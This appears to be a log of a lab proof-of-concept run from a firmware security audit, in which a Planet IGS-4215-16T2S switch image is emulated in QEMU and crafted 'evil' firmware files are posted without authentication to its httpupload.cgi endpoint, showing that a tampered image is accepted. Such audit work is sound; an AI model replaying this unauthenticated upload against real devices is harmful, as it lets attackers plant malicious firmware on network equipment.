@@ -1,0 +1,37 @@
++   1.6s firmware Boa command line: /bin/boa -c /etc
++   1.6s initramfs: vendor CPIO 6206464 bytes + /lab,/sqfs,/modsqfs add-on 23269888 bytes -> malta.cpio.gz 13709923 bytes
++   1.6s qemu: qemu-system-mips -M malta -cpu 24Kf -accel tcg,thread=single -m 256M -smp 1 -display none -monitor none -serial stdio -no-reboot -kernel /home/tangzhizhuo/datasets/kernels/mipseb/vmlinux-4.19.0-21-4kc-malta -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Planet/IGS-4215-16T2S__B11-22/_work/malta.cpio.gz -append 'console=ttyS0,115200 rdinit=/lab/init rootfstype=ramfs loglevel=7 panic=1' -nic user,model=pcnet,restrict=on,net=192.168.1.0/24,host=192.168.1.2,hostfwd=tcp:127.0.0.1:57481-192.168.1.254:80 -pidfile /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Planet/IGS-4215-16T2S__B11-22/_work/malta.pid
++   1.6s qemu pid 4013952, http://127.0.0.1:57481 -> guest 192.168.1.254:80
++  30.1s GET / -> 200, 218 bytes, Server: Hydra/0.1.8
++  30.2s GET /cgi-bin/dispatcher.cgi?cmd=0 -> 200, 1405 bytes, Server: Hydra/0.1.8
++  30.7s guest command 'sh /lab/clean.sh' -> done
++  30.7s POST /cgi-bin/httpupload.cgi  file=evil_badcrc.bix (6657887 bytes, md5 60ebf4f2dbb52fe4324705eda04db926) - no cookie, no Authorization header
++  31.4s   -> HTTP 200, 503 bytes response in 0.7s, body says: 'Image CRC32 Error'
++  32.4s guest command 'sh /lab/state.sh 1_badcrc' -> done
++  54.9s guest command 'sh /lab/state.sh 1_badcrc_after' -> done
++  55.4s guest command 'sh /lab/clean.sh' -> done
++  55.4s POST /cgi-bin/httpupload.cgi  file=evil_badmagic.bix (6664874 bytes, md5 9d9102012062101c2b761d25aaa67e87) - no cookie, no Authorization header
++  56.1s   -> HTTP 200, 507 bytes response in 0.7s, body says: 'Image Signature Error'
++  56.6s guest command 'sh /lab/state.sh 2_badmagic' -> done
++  79.1s guest command 'sh /lab/state.sh 2_badmagic_after' -> done
++  79.6s guest command 'sh /lab/clean.sh' -> done
++  79.6s POST /cgi-bin/httpupload.cgi  file=evil.bix (6657887 bytes, md5 425c2c1e9c52dc8a43db71a68cfa528f) - no cookie, no Authorization header
++  80.3s   -> HTTP 502, 131 bytes response in 0.7s, body says: '502 Bad Gateway'   (same reply as for the genuine vendor image = image accepted)
++  80.8s guest command 'sh /lab/state.sh 3_evil' -> done
++ 103.3s guest command 'sh /lab/state.sh 3_evil_after' -> done
++ 103.8s guest command 'killall polld' -> done
++ 104.3s guest command 'sh /lab/clean.sh' -> done
++ 104.3s POST /cgi-bin/httpupload.cgi  file=evil.bix (6657887 bytes, md5 425c2c1e9c52dc8a43db71a68cfa528f) - no cookie, no Authorization header
++ 104.9s   -> HTTP 502, 131 bytes response in 0.6s, body says: '502 Bad Gateway'   (same reply as for the genuine vendor image = image accepted)
++ 105.4s guest command 'sh /lab/state.sh 4_evil_manual' -> done
++ 123.9s guest command 'sh /lab/manual.sh' -> done
++ 124.4s guest command 'sh /lab/state.sh 4_evil_manual_after' -> done
++ 124.9s guest command 'killall polld' -> done
++ 125.4s guest command 'sh /lab/clean.sh' -> done
++ 125.4s POST /cgi-bin/httpupload.cgi  file=orig.bix (6664874 bytes, md5 2996ce6fece82e25e1992f8d5edb65f5) - no cookie, no Authorization header
++ 126.3s   -> HTTP 502, 131 bytes response in 0.9s, body says: '502 Bad Gateway'   (same reply as for the genuine vendor image = image accepted)
++ 126.8s guest command 'sh /lab/state.sh 5_orig' -> done
++ 145.3s guest command 'sh /lab/manual.sh' -> done
++ 145.8s guest command 'sh /lab/state.sh 5_orig_after' -> done
++ 145.8s PoC sequence finished
++ 145.8s QEMU exit 0, console 43827 bytes
